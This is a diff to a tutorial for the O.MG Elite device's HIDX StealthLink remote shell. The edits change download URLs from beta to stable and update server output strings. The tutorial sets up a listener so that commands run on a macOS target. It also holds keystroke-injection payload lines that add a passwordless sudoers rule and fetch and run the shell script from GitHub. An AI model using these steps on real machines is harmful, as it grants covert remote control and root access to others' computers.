@@ -33,13 +33,13 @@ What you will need:
   `sudo apt install -y python3 python3-pip`
   (Note: If this does not work, please review how to install software on your choice of Linux distribution.)
 - Download the following script to your server, via the command: 
-  `curl -O https://raw.githubusercontent.com/O-MG/O.MG-Firmware/beta/tools/HIDX/python/stealthlink-client-universal.py`
+  `curl -O https://raw.githubusercontent.com/O-MG/O.MG-Firmware/stable/tools/HIDX/python/stealthlink-client-universal.py`
 - You may now start the server, via the command: 
   `python3 ./stealthlink-client-universal.py 0.0.0.0 1234`
 - You should now see the following message to show the server has started: 
-  `Server Listening on 0.0.0.0:1234`
+  `[*]Server Listening on 0.0.0.0:1234`
 - Later in Step 3, after the O.MG Device connects to your "Catcher" server, you should see a similar message to the following:     
-  `Client connected from: 192.168.1.151:9134`
+  `[+]O.MG Device connected from: 192.168.1.151:9134`
 
 ## 3. Configure O.MG Device
 Please ensure that you have an O.MG Elite Device running the the latest v3 Firmware. If you are not sure, please update your O.MG Device via the [WebFlasher](https://o-mg.github.io/WebFlasher/).
@@ -71,7 +71,7 @@ You should configure your O.MG Device to connect via Station Mode to your Wirele
 <img width="269" alt="omg-webui-settings-net" src="https://github.com/O-MG/O.MG-Firmware/assets/68128502/30444d30-d21c-4efb-b1ef-862f06a3331b">
 
 Your O.MG Device will now reboot, and will attempt to join your Wireless Network. At this point, on the Linux "Catcher" server, you should see a message in your Terminal similar to this:
-`Client connected from: 192.168.1.151:9134`
+`[+]O.MG Device connected from: 192.168.1.151:9134`
 
 
 ## 4. Testing on Target Host
@@ -79,7 +79,7 @@ For this step, we will manually setup the Target Host to get a feel for how ever
 
 For this tutorial we'll be using macOS 13.5 Ventura installed with `brew` installed (https://brew.sh/)
 
-- We will need to download the script from [https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/hidxshell.py](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/hidxshell.py)
+- We will need to download the script from [https://github.com/O-MG/O.MG-Firmware/blob/stable/tools/HIDX/python/hidxshell.py](https://github.com/O-MG/O.MG-Firmware/blob/stable/tools/HIDX/python/hidxshell.py)
   You will need to locate the download file and place it in directory (from this example `/root/payload`, not covered here)
 - Install python3 by running
   ```python
@@ -114,9 +114,9 @@ Go back to the Linux "Catcher" server, and the Python3 terminal window.
 
 You should now see the following:
 ```
-!!!! Client connected from 192.168.1.151:9134
-HIDX Shell (type '%quit' to exit)
-$
+[+]O.MG Device connected from 192.168.1.151:9134
+HIDX StealthLink Universal Client (type '%quit' to exit)
+
 ```
 
 You can now enter a command within this Terminal window, and it will execute on the macOS host.
@@ -155,7 +155,7 @@ STRINGLN python3 -m ensurepip
 STRINGLN mkdir ~/payload && cd ~/payload/
 STRINGLN pip3 install libusb_package pyusb
 STRINGLN echo '%admin ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers.d/hxs
-STRINGLN wget https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/hidxshell.py
+STRINGLN wget https://raw.githubusercontent.com/O-MG/O.MG-Firmware/stable/tools/HIDX/python/hidxshell.py
 CTRL x
 STRINGLN y
 STRINGLN chmod +x setup.sh && ./setup.sh && rm ./setup.sh
